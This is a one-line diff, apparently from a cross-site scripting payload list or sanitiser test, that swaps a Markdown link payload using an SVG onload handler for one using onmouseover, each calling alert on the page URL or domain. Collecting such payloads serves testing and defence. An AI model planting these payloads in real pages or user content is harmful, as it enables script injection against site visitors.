@@ -1,1 +1,1 @@
-[XSS]("><svg/onload=alert(document.URL)>)
+[XSS]("><svg/onmouseover=alert(document.domain)>)
